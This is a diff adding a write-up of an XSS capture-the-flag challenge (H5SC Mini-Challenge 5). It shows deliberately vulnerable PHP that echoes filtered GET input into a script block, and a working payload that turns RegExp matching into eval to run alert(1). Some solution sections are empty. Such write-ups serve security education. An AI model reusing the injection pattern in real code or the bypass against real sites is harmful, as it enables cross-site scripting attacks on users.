@@ -1,0 +1,102 @@
+# H5SC Mini-Challenge 5
+
+This Min-Challenge was created with two things in mind: ECMA Script 6 Symbols and XXN attacks. Both are highly interesting, especially with complex JavaScript-heavy applications in mind - but similarly, require a couple of stars to be aligned the right way. 
+
+## Source Code
+
+This is the PHP source code we used for the challenge:
+
+```php
+<?php
+header('X-Frame-Options: DENY');
+header('X-Content-Type-Options: nosniff');
+header('X-Download-Options: noopen');
+header('Content-Type: text/html; charset=utf-8');
+?>
+<!doctype html>
+<h6>A challenge by Masato, FD and .mario</h6>
+<h1>The XSS Metaphor</h1>
+<p>
+Is it real?
+<br>
+Can it be?
+<br>
+What is the meaning of life?
+<br>
+Can you execute <code>alert(1)</code> in this origin?
+<br>
+Is the vulnerable parameter called <code>xss</code>? 
+<br>
+Does it matter?
+</p>
+<script type="text/javascript">
+<?php
+$_GET['xss'] = isset($_GET['xss']) ? $_GET['xss'] : '1';
+?>onload=onhashchange=func;
+function func(){
+	try{
+        <?php echo preg_replace('/[^0-9A-Za-mo-z.\[\]=]/', ' ', $_GET['xss']);?>;
+		u=location.hash.slice(1);
+		if(u.match(/^https?:\/\/cure53.de\//)) {
+	            "/"+u.match(/\\/);
+	    		location=u;
+		}
+	}catch(e){
+	    	throw <?php echo preg_replace('/[^0-9A-Za-mo-z.\[\]=]/', ' ', $_GET['xss']);?>;
+	}
+}
+</script>
+<p>In scope are recent Chrome, Edge and Firefox browsers.
+<br>
+There is more than one expected solution. One easy, one hard. Experts will find both. User interaction is not required.</p>
+<h2>Winners</h2>
+<ol>
+	<li>You?</li>
+</ol>
+<p>
+Mail <a href="mailto:mario@cure53.de">.mario</a> or <a href="mailto:filedescriptor@cure53.de">FD</a> or <a href="mailto:masato@cure53.de">Masato</a> if you did it :)
+</p>
+```
+As you can see, the challenge here is, that we do have an injection but it is heavily restricted and only allows for a very small range of characters. Letters other than `[^0-9A-Za-mo-z.\[\]=]` will be replaced with an empty space, rendering most reasonable script-payloads to be useless.
+
+## Expected Solution One
+
+The first expected solution, basically the idea the challenge was born around was the use of ECMA Script 6 Symbols. Symbols are a very powerful feature but don't receive too much attention in the XSS community. Maybe because they are quite crude in their goals, overly specific - and yet another multi-tool hidden behind one single feature.
+
+Mozilla's MDN has a great write-up about symbols, other websites have goo info too:
+ * https://developer.mozilla.org/en-US/docs/Web/JavaScript/Reference/Global_Objects/Symbol
+ * http://blog.keithcirkel.co.uk/metaprogramming-in-es6-symbols/
+ * http://www.2ality.com/2014/12/es6-symbols.html
+
+Yep, that's JavaScript Meta-Programming right there :)
+
+Now, here is our model solution, working in Chrome 51:
+
+```html
+<a 
+      href="https://html5sec.org/minichallenges/5?xss=RegExp.prototype[Symbol.match]=eval#https://cure53.de/=1&#x2028;alert(1)" 
+      target="_blank"
+>CLICK</a>
+```
+
+The following code would be injected into the page:
+
+```javascript
+RegExp.prototype[Symbol.match]=eval
+```
+
+This code would turn the `Regex.match()` into an actual `eval`. By then matching the following string, the `eval` would receive first a label called `http:` and then, in the next line, a value that is `alert(1)`. Done - challenge solved :)
+
+```
+https://cure53.de/=1&#x2028;alert(1)
+^label ^comment     ^newline ^alert :D
+```
+
+## Expected Solution Two
+
+## Unexpected Solutions
+
+## Solvers
+
+1. @xrekkusu 10 chars 
+
